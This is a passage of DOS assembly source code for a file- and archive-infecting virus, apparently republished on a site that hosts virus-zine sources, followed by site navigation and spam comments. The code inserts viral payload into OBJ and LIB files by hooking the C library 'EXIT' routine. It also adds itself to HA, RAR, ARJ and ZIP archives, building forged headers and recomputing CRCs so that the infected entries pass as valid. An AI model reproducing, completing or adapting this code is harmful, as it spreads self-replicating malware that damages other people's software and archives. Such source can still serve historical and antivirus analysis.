+    pop     dx      ;ptr to end A0 & virus 
+    pop     bx      ;restore file handle 
+rezka 
+    lea     si, [rzheap] 
+    lea     di, [heap] 
+    DO      ;@repeat: 
+        sto_byte LEDATA 
+        mov     ax, dx 
+        sub     ax, si 
+        MIN     ax, 3E0h 
+        push    ax         ;block size 
+        add     ax, 4 
+        stosw 
+        sto_byte 1 
+        mov     ax, si 
+        sub     ax, offset rzheap 
+        stosw 
+        pop     cx 
+/----crc-------------------\ 
+        add     al, byte ptr [di-4] 
+        add     al, byte ptr [di-5] 
+        add     al, ah 
+        add     al, LEDATA+1 
+        DO 
+            add al, byte ptr [si] 
+            movsb 
+        CYCLE LU 
+        neg    al 
+        stosb 
+\--------------------------/ 
+        cmp     si, dx 
+    CYCLE B ;    jb      @repeat 
+
+    sub     di, (offset heap)+3E7h 
+    push    di   ;razmer wtorogo finserta 
+
+seek_pos(posA0)???? 
+     mov     dx, [posA0.lo] 
+     mov     cx, [posA0.hi] 
+     call    dosseek 
+write (heap, [objhdr.recsize]+3) 
+     mov     cx, [objhdr.recsize] 
+     add     cx, 3 
+     call    doswrite_from_heap 
+f_insert (heap+[objhdr.recsize], 3E7h-([objhdr.recsize]+3)) 
+     mov     si, ax 
+     add     si, dx 
+     mov     cx, 3E7h 
+     sub     cx, ax 
+     add     di, cx 
+     mov     [lib_dict_offset], di 
+     adc     [lib_dict_offset.hi], 0 
+     push    cx 
+      call    dostell 
+     pop     cx 
+     call    f_insert 
+read (objhdr, 22h) 
+---- skip FIXUPP if present 
+     call    read_buf_22 
+     cmp     [objhdr.rectype], FIXUPP 
+     DOIF E 
+        sub     ax, 3 
+        sub     ax, [objhdr.recsize] 
+     DONE 
+     call    dosseek_cur_neg_ax 
+f_insert (heap+3E7h, virrsize-3E7h) 
+     lea     si, [heap+3E7h] 
+    pop     cx  ;virrsize-3E7h 
+    call    f_insert 
+-process-segment------------ 
+    mov     dx, [pos98.lo] 
+    mov     cx, [pos98.hi] 
+    call    dosseek 
+    call    read_buf_22 
+    call    dosseek_cur_neg_ax 
+    mov     ax, [fisize] 
+    add     word ptr [shift_buffer.segsize], ax 
+/----crc-------------------\ 
+    mov     cx, [objhdr.recsize] 
+    lea     si, [vir_heap._objhdr] 
+    inc cx 
+    lodsb 
+    DO 
+        add al, byte ptr [si] 
+        inc si 
+    CYCLE LU 
+    neg     al 
+    mov     byte ptr ds:[si], al 
+\--------------------------/ 
+    jmp     DosWrite_shbuf_22 
+
+ 
+-≈--[process LIB]---------------------------------------------------------≈- 
+pblabel process_lib 
+CALL CHECK_PROCESS_NAME 
+ ‚™ ß†‡†¶•≠®• LIB ß†≠®¨†•‚ ¨≠Æ£Æ ¢‡•¨•≠® 
+ Ì‚Æ ·‚Æ®‚ §•´†‚Ï Ø‡® ‡†°Æ‚• NDD, PKLITE, TLINK, etc 
+
+    cmp     byte ptr [libhdr.lib_hdr_dict_offs], 0 
+    jne     lib$ret ;already infect 
+    DO                                      ;infect exitcode of 'C' program 
+        mov     di, 8                       ;search for 'EXIT' 
+        lea     si, [vir_heap._libhdr] 
+        call    calculate_crc    ;<add si,3 
+; ß†‡†¶•≠®• '___write', '__ioalloc_' ®‚Ø 
+        cmp_ax_CRC32w <80h, 6, 0, 4, 'E', 'X', 'I', 'T'>      ;< BORLAND 
+        je      exfound 
+        cmp_ax_CRC32w <80h, 6, 0, 4, 'e', 'x', 'i', 't'>      ;< WATCOM 
+        je      exfound 
+        mov     dx, 10h-HDRBUFSIZE 
+        call    dosseek_cur_cx_1 
+        mov     cx, 10h 
+        div     cx 
+        mov     [virobjblk], ax 
+        call    read_buf_22 
+        cmp     al, HDRBUFSIZE 
+    CYCLE E 
+end_process_dictionary: 
+lib$ret:    ret 
+
+ 
+pblabel exfound 
+    cmp     byte ptr [libhdr+14h], 32h 
+    je      lib$ret 
+    call    process_obj ;hmmm... 
+    jc      lib$ret 
+    call    dosseek_bof 
+    call    read_buf_22 
+    mov     ax, [lib_dict_offset] 
+    add     [libhdr.lib_hdr_dict_offs.lo], ax 
+    adc     [libhdr.lib_hdr_dict_offs.hi], 0 
+    call    write_exehdr 
+    call    dosseek_bof 
+    call    doswrite_shbuf_22 
+¢ ·´Æ¢†‡•:  §´Ô ¢·•Â ß†Ø®·•© > exit_ §Æ°†¢®‚Ï ‡†ß¨•‡ ¢·‚†¢™® ¢ Ø†‡†£‡†‰†Â 
+seek (lib_hdr_dict_offs) 
+    mov     cx, [libhdr.lib_hdr_dict_offs.hi] 
+    mov     dx, [libhdr.lib_hdr_dict_offs.lo] 
+    call    dosseek 
+    DO 
+        lea     dx, [heap] 
+        mov     cx, LIB_DICTIONARY_ENTRY_SIZE 
+        call    dosread                 ; read (heap, 0x200) 
+        mov     dx, LIB_DICTIONARY_ENTRY_SIZE 
+        cmp     ax, dx                  ; ØÆ‚Æ¨ ·§•´†© Á•‡•ß SAHF 
+        jne     end_process_dictionary  ;< ØÆ·´• Ì‚Æ£Æ ≠†§Æ-°Î 
+        call    dosseek_cur_neg_dx      ; ·‚‡„≠™•©‚®‚Ï extended dictionary. 
+        lea     si, [heap]              ; process:) 
+        mov     cx, 25h 
+        DO 
+            lodsb 
+            push    si 
+            mov     ah, ch   ;ch=0 
+            add     ax, ax 
+            DOIF NZ 
+                add     ax, offset heap 
+                xchg    si, ax 
+                lodsb 
+                mov     ah, ch   ;ch=0 
+                add     si, ax 
+                cmp     word ptr [si], UNINIT 
+virobjblk equ word ptr ($-2) 
+                DOIF A 
+                    mov     ax, [lib_dict_offset] 
+                    shr     ax, 4 
+                    add     word ptr [si], ax 
+                DONE 
+            DONE 
+            pop     si 
+        CYCLE LU 
+        mov     cx, LIB_DICTIONARY_ENTRY_SIZE 
+        call    doswrite_from_heap      ; write (heap, 0x200) 
+    CYCLE 
+---------------------------------------------------------------------------- 
+
+-≈--[process HA]---------------------------------------------------------≈- 
+pblabel process_ha 
+int 2bh 
+    mov     ax, [hahdr.filecnt] 
+    inc     ax 
+    mov     [hafcount], ax 
+    mov     ax, HDRBUFSIZE - (size ha_main) 
+    call    dosseek_cur_neg_ax 
+    jmp     sss 
+pblabel cycle8 
+seek(size ha_file_hdr)+size name+machine+1 
+    lea     si, [vir_heap._hahdr.ha_name] 
+    mov     cx, 42h ; max length name 
+    DO 
+        lodsb 
+        and     al, al 
+    CYCLE LUNZ 
+    jcxz    error_exit2 
+    lodsb 
+    mov     ah, 0 
+    sub     cx, 34h 
+    sub     ax, cx 
+    sbb     cx, cx                            ;<cx=0 
+    add     ax, [hahdr.ha_compress_size.lo] 
+    adc     cx, [hahdr.ha_compress_size.hi] 
+    xchg    dx, ax 
+    call    dosseek_cur 
+sss: 
+read(header) 
+    call    read_buf_22 
+    cmp     [hahdr.ha_ver_method], HA_METHOD_STORED 
+    je      error_exit2 
+    cmp     al, HDRBUFSIZE 
+    je      cycle8 
+    cmp     al, 0 
+    jne     error_exit2 
+/+- CREATE HAHDR -+- 
+    lea     di, [vir_heap._crthdr] 
+    sto_byte  HA_METHOD_STORED 
+    call    store_fisize 
+    lea     si, [vir_heap._arx_crc] 
+    movs4                   ;d;file crc_32 
+    call    create_dtim1 
+    sto_byte 0              ;    sto_word '/' 
+    call    store_fname 
+    sto_two_byte    0, 2 
+    sto_two_byte    1, 20h 
+\+- CREATE HAHDR -+- 
+    mov     cx, [fnamesize] 
+    add     cx, SIZE ha_file_hdr + 3 ; 0h 
+    lea     dx, [vir_heap._crthdr] 
+    call    doswrite 
+    mov     cx, word ptr [fisize] 
+    mov     dx, word ptr [fioff] 
+    call    doswrite 
+    mov     dx, 2 
+    call    dosseek_cx_0 
+    mov     cx, 2 
+    lea     dx, [vir_heap._hafcount] 
+    jmp     doswrite 
+---------------------------------------------------------------------------- 
+
+-≈--[process RAR]---------------------------------------------------------≈- 
+pblabel process_rar 
+    DO 
+        cmp     [rarhdr.rar_head_type], 73h ; 
+        DOIF E ;test for multi-volume archive (?) 
+            test    byte ptr [rarhdr.rar_head_flags], 1h 
+            DOIF NZ 
+pblabel error_exit2 
+    ret 
+            DONE ; remove Authenticity information present flag 
+            and     byte ptr [rarhdr.rar_head_flags], not 20h 
+            call    dosseek_cur_neg_ax 
+            mov     di, SIZE rar_main_hdr - 2 
+            lea     si, [vir_heap._rarhdr.rar_head_type] 
+            call    Calculate_CRC 
+            mov     [rarhdr.rar_head_crc], cx 
+            call    DosWrite_shbuf_22 
+        DONE 
+        cmp     [rarhdr.rar_method], RAR_METHOD_STORED 
+        je      error_exit2 
+        mov     dx, [rarhdr.rar_f_head_size] 
+        sub     dx, HDRBUFSIZE 
+        sbb     cx, cx 
+        test    byte ptr [rarhdr.rar_head_flags.1], 80h 
+        DOIF NZ 
+            add     dx, [rarhdr.rar_compressed_size.lo] 
+            adc     cx, [rarhdr.rar_compressed_size.hi] 
+        DONE 
+        call    dosseek_cur 
+        call    read_buf_22 
+pr_rar: 
+        and     ax, ax ;if eof 
+        EXIT Z 
+            cmp     [rarhdr.rar_head_type], 74h 
+    CYCLE BE            ; if marker block  or archive header 
+    push    ax 
+/+- CREATE RARHDR 1.50 -+- 
+    LEA     di, [vir_heap._crthdr+2] 
+    sto_two_byte    74h, 0 
+    sto_byte        80h 
+    call    sto_fnamesize_20 
+    call    store_fisize 
+    stosb                   ;rar_host_os    =0 
+    lea     si, [vir_heap._arx_crc] 
+    movs4                   ;d;file crc_32 
+    call    create_dtim1 
+    sto_two_byte 0Fh, RAR_METHOD_STORED 
+    sto_word_   <[fnamesize]> 
+    mov     al, 20h 
+    call    stosw_sto_0 
+    call    store_fname 
+    lea     si, [vir_heap._crthdr+2] 
+    sub     di, si 
+    call    Calculate_CRC 
+    mov     word ptr [crthdr], cx ;[si-2] (?) 
+\+- CREATE RARHDR -+- 
+    pop     ax 
+    call    dosseek_cur_neg_ax 
+    mov     cx, SIZE rar_file_hdr 
+    JMP     f_insert_hdr_und_file 
+---------------------------------------------------------------------------- 
+include add2arj.as1 
+-≈--[process ARJ]---------------------------------------------------------≈- 
+    DO   ;seek_cur(arj_bas_hdr_size+0Ah+arj_compressed_size-22h) 
+        mov     dx, [arjhdr.arj_bas_hdr_size] 
+        sub     dx, HDRBUFSIZE-0Ah 
+        sbb     cx, cx 
+        cmp     [arjhdr.arj_original_size.lo], cx 
+        DOIF NE ; if first header - (great BUG) 
+            add     dx, [arjhdr.arj_compressed_size.lo] 
+            adc     cx, [arjhdr.arj_compressed_size.hi] 
+            cmp     [arjhdr.arj_compres_method], ARJ_METHOD_STORED 
+            DOIF E 
+pblabel error_exit3 
+                ret 
+            DONE 
+        DONE 
+        call    dosseek_cur 
+        call    read_buf_22 
+pblabel process_arj 
+        test    [arjhdr.arj_flags], 4h ;test for multi-volume archive (?) 
+        jnz     error_exit3 
+        cmp     [arjhdr.arj_bas_hdr_size], 0 
+    CYCLE NE 
+    push    ax  ; 
+/+- CREATE ARJHDR -+- 
+    lea     di, [vir_heap._crthdr] 
+    lea     si, arj_h 
+    movsw   ;arj_id 
+    call    sto_fnamesize_20 
+    movsw ;31e 
+    mov     al, 1 
+    stosw ;1 
+    dec     ax 
+    call    create_dtim 
+    call    store_fisize 
+    movs4       ;d;file crc_32 
+    sto_word 0 
+    stos2w           ;0 
+    call    store_fname ;*;name 
+    stosw           ;0 
+    push    di 
+    lea     si, [vir_heap._crthdr.arj_first_hdr_size] 
+    sub     di, si 
+    call    calculate_crc 
+    pop     di 
+    xchg    ax, cx 
+    call    st_dx_0 
+\+- CREATE ARJHDR -+- 
+    pop     ax 
+    call    dosseek_cur_neg_ax 
+    mov     cx, 2Ah         ;SIZE zip_local_header 
+pblabel f_insert_hdr_und_file 
+    CALL    f_insert_hdr 
+    mov     cx, word ptr [fisize] 
+    mov     si, word ptr [fioff] 
+    jmp     f_insert 
+---------------------------------------------------------------------------- 
+include add2zip.as1 
+-[create zip headers]------------------------------------------------------- 
+pblabel create_zip 
+    LEA     di, [vir_heap._crthdr] 
+    lea     si, zip_h 
+    movsw ;'KP' 
+    lodsw ;304 
+    DOIF  NZ ;CENTRAL_FLAG              ;        $$if central 
+        sto_word ZIP_CNL_ID 
+        mov     ax, word ptr ds:[si] ;20d;?ver? 
+    DONE 
+    stosw 
+    movsw ;14 
+    mov     ax, 2 
+    pushf 
+    call    create_dtim 
+    add_si4 
+    movs4     ;d;file crc_32 
+    call    store_fisize 
+    mov     ax, [fnamesize] 
+    call    stosw_sto_0 ;extra field size =0 
+    popf 
+    DOIF NZ ;CENTRAL_FLAG        ;        $$if central 
+        stos3w ;=0 
+        mov     al, 20h 
+        call    stosw_sto_0 
+        add_di4 
+    DONE 
+pblabel store_fname            ;*;name 
+    mov     cx, [fnamesize] 
+    rep     movsb 
+pblabel error_exit1 
+    ret 
+---------------------------------------------------------------------------- 
+-≈--[process ZIP]---------------------------------------------------------≈- 
+pblabel cycle1 
+    mov     dx, [ziphdr.zip_size_fname] 
+    sub     dx, 4 
+    sbb     cx, cx 
+    add     dx, [ziphdr.zip_extra_field_length] 
+    cmp     [ziphdr.zip_compression_method], ZIP_METHOD_STORED 
+    je      mustdie 
+    add     dx, [ziphdr.zip_compressed_size.lo] 
+    adc     cx, [ziphdr.zip_compressed_size.hi] 
+    call    dosseek_cur 
+    call    read_buf_22 ; read(ziphdr, sizeof(zipcnthdr)) 
+pblabel process_zip 
+$BEEP$ 
+    DOIF E 
+
+    DONE 
+    cmp     word ptr [ziphdr.zip_loc_sign.hi], ZIP_LCL_ID 
+    je      cycle1 
+    cmp     word ptr [ziphdr.zip_loc_sign.hi], ZIP_CNL_ID 
+    jne     error_exit1 
+    call    create_zip 
+    mov     dx, - HDRBUFSIZE ; SIZE zip_local_header 
+    call    dosseek_cur_cx_1 
+    mov     [crthdr.zip_rel_off_of_loc_hdr_.lo], ax 
+    mov     [crthdr.zip_rel_off_of_loc_hdr_.hi], dx 
+    mov     cx, SIZE zip_local_header ;1e 
+    call    f_insert_hdr_und_file 
+    jmp     proc_cnt 
+    DO 
+ seek_cur(ziphdr.filename_length_+ziphdr.extra_field_length_ 
+ +ziphdr.file_comment_length_) 
+        mov     dx, [ziphdr.zip_size_fname_] 
+        add     dx, [ziphdr.zip_extra_field_length_] 
+        add     dx, [ziphdr.zip_file_comment_length_] 
+        add     dx, 0Ch 
+        call    dosseek_cur_cx_0 
+pblabel proc_cnt 
+        call    read_buf_22 
+        cmp     [ziphdr.zip_centr_sign_.lo], ZIP_SIGN 
+        jne     error_exit1 
+        cmp     word ptr [ziphdr.zip_centr_sign_.hi], ZIP_CNL_ID 
+    CYCLE E 
+    cmp     word ptr [ziphdr.zip_centr_sign_.hi], ZIP_END_ID 
+    jne     error_exit1 
+    call    dosseek_cur_neg_ax  ; seek_cur(-sizeof(zip_centr_header)) 
+    inc     [ziphdr.ttl_num_of_ent_on_this_disk] 
+    inc     [ziphdr.ttl_num_of_ent_in_the_cent_dir] 
+    add     [ziphdr.size_of_the_central_directory.lo], size zip_central_header 
+    mov     ax, [fnamesize] 
+    cwd     ;DX := 0 
+    add     [ziphdr.size_of_the_central_directory.lo], ax 
+    adc     [ziphdr.size_of_the_central_directory.hi], dx 
+    add     ax, [fisize] ;[zip_compressed_size.lo] 
+    add     ax, SIZE zip_local_header 
+    add     [ziphdr.off_of_strt_of_cent_directory.lo], ax 
+    adc     [ziphdr.off_of_strt_of_cent_directory.hi], dx 
+    mov     cx, SIZE zip_end_header 
+    call    DosWrite_shbuf  ;write zip_end_header 
+    cmp     dx, bp  ;zf=0 
+    call    create_zip  ; create_centr_header 
+    mov     dx, -SIZE zip_end_header ;-16 
+    call    dosseek_cur_cx_1 
+    mov     cx, SIZE zip_central_header 
+---------------------------------------------------------------------------- 
+
+%NOINCL 
+.SALL 
+
+shift_buffer_size = 13h 
+pblabel f_insert_hdr 
+    add     cx, [fnamesize] 
+pblabel f_insert_hdr_wirhout_fname 
+    LEA     si, [vir_heap._crthdr] 
+pblabel f_insert 
+    push    dx ax 
+    push    cx      ; insert_size 
+    xor     cx,cx   ; cx := 0 
+    sub     ax, HDRBUFSIZE 
+    sbb     dx, cx 
+    mov     [beg_pos.hi], dx 
+    mov     [beg_pos.lo], ax 
+    dec     cx      ; cx := -1 
+    mov     dx, - HDRBUFSIZE 
+    mov     al, 2   ; seek_end ( - shift_buffer_size ) 
+    call    DosSeek_all 
+    DO 
+        call    read_buf_22    ; read ( shift_buffer, shift_buffer_size ) 
+        pop     dx             ; seek_cur ( insert_size - shift_buffer_size ) 
+        push    dx 
+        sub     dx, HDRBUFSIZE   ; sub dx,ax (?) 
+        call    dosseek_cur_cx_0 
+        call    DosWrite_shbuf_22 ; write ( shift_buffer, shift_buffer_size ) 
+        pop     dx         ; seek_cur ( - insert_size - 2*shift_buffer_size ) 
+        push    dx 
+        add     dx, HDRBUFSIZE*2 
+        call    dosseek_cur_neg_dx      ; #### DX:AX=curpos 
+        cmp     dx, [beg_pos.hi] 
+        REPEAT A 
+        cmp     ax, [beg_pos.lo] 
+    CYCLE A 
+-+--------+- seek for write -+--------+- 
+    pop     ax      ; insert_size 
+    pop     dx cx 
+    push    ax 
+    call    dosseek 
+    mov     dx, si 
+    pop     cx 
+    call    DosWrite 
+    jmp     dostell 
+---------------------------------------------------------------------------- 
+shift_buffer_size = 22h 
+
+---------------------------------------------------------------------------- 
+pblabel sto_fnamesize_20 
+    mov     ax, 20h 
+    add     ax, [fnamesize] 
+    stosw 
+    ret 
+---------------------------------------------------------------------------- 
+
+---------------------------------------------------------------------------- 
+pblabel store_fisize 
+    xor     dx, dx 
+    sto_word_ <[fisize]> ;.filesize 
+    xchg    dx, ax 
+pblabel st_dx_0 
+    stosw     ;d;hdr crc 
+    xchg    ax, dx 
+pblabel stosw_sto_0 
+    stosw 
+    sto_word 0 
+    ret 
+---------------------------------------------------------------------------- 
+
+---------------------------------------------------------------------------- 
+pblabel create_dtim 
+    call        stosw_sto_0 
+pblabel create_dtim1 
+    sto_word    TIMEMARKER   ;time  = const TIMEMARKER 
+    sto_word_   <[host_arx_date]> 
+    ret 
+---------------------------------------------------------------------------- 
+pblabel write_sizemarker 
+write garbage 
+    lea     di, [heap] ;from heap 
+    mov     ax, SIZEMARKER+SIZEMARKER_MOD 
+    CALL    SHIT_AX 
+    ;write virus 
+    call    seek_end       ;dx:ax - file size 
+    xor     dx, dx 
+    mov     cx, SIZEMARKER 
+    div     cx 
+    sub     cx, dx 
+    add     cx, SIZEMARKER_MOD 
+    jmp    doswrite_from_heap 
+
+---------------------------------------------------------------------------- 
+xEXE        db      '.EXE' 
+xCOM        db      '.COM' 
+pblabel hdrs 
+            CRC32w  <'P','K','',''>       ;ZIP 
+            CRC32w  < ptr ($-2)
+
+Share this article
+← previous
+next →
+New to Neperos ? Sign Up for free
+Let's discover also
+W32/64.Heaven (Source code)
+valhalla
+@eZine • 10 months ago
+Playstation apply PPF files source code
+Playstation
+@PS_2 • 7 years ago
+W32/1SC.To_Be (Source code)
+valhalla
+@eZine • 10 months ago
+JS.Protato (Source code)
+valhalla
+@eZine • 10 months ago
+W32.Evolus (Source code)
+valhalla
+@eZine • 10 months ago
+Win32.Kitti (Source code)
+valhalla
+@eZine • 10 months ago
+Matlab.MicrophoneFever2 (Source code)
+valhalla
+@eZine • 10 months ago
+Infected Voice #4 RC-777. Mashka. (source code)
+Infected Voice
+@eZine • 9 months ago
+Infected Voice #4 RCE-385 (source code)
+Infected Voice
+@eZine • 9 months ago
+Infected Voice #4 MC -512 (source code)
+Infected Voice
+@eZine • 9 months ago
+Recent Articles
+THE SHIP OF HEAVEN
+Immanuel Velikovsky
+@Samantha • 9 hours ago
+Hygla long weekend
+Hygla
+@Hygla • 9 hours ago
+The segestria and its executioner
+Green Sphere
+@dubert • 10 hours ago
+ON TESTING THE POLAR CONFIGURATION
+Immanuel Velikovsky
+@Samantha • 15 hours ago
+Via Manno anni 80 Cagliari
+Sardegna Ricette e varie
+@AniphaeS • 1 day ago
+THE MYTHICALLY BASED PLANETARY MODEL
+Immanuel Velikovsky
+@Samantha • 1 day ago
+ON MARS AND PESTILENCE
+Immanuel Velikovsky
+@Samantha • 1 day ago
+Hygla Greenwich Market
+Hygla
+@Hygla • 1 day ago
+Hygla Einer
+Hygla
+@Hygla • 1 day ago
+The Wide Window
+books corner
+@bluewillow • 1 day ago
+Recent Comments
+@guest
+17 Dec 2026
+ремонт коробки автомат
+@guest
+17 Dec 2026
+установка розеток, выключателей; Монтаж, ремонт или замена осветительных приборов
+@guest
+16 Dec 2026
+Варианты исполнения дивана Честер:
+@guest
+12 Dec 2026
+新成人网站 提供创新的成人娱乐内容。发现 有保障的色情中心 以获得现代化的体验。
+@guest
+11 Dec 2026
+This post creates a meaningful and positive atmosphere for discussion thanks to its clear wording and relaxed conversational style throughout.
+@SueMe
+6 Dec 2026
+Dali, my favourite painter
+Lost Civilizations (@lostcivilizations)
+6 Dec 2026
+Thank you for creating this amazing channel! I find it surprising that much of the scientific community has been slow to embrace Velikovsky's research. Thanks again!
+@AniphaeS
+4 Dec 2026
+Mi sembra circa 100-150gr
+@Adelaide
+3 Dec 2026
+Bene, Quanto yogurt per una porzione?
+@guest
+2 Dec 2026
+so iis it true the NY courts enable and incite coersion money coming from shadow parts of the goverment? i gave you evidence and a feder goverment building inciting it. what did you find?444
+a Francesco Arca production 2016 - 2026
+Terms of Service - Privacy Policy
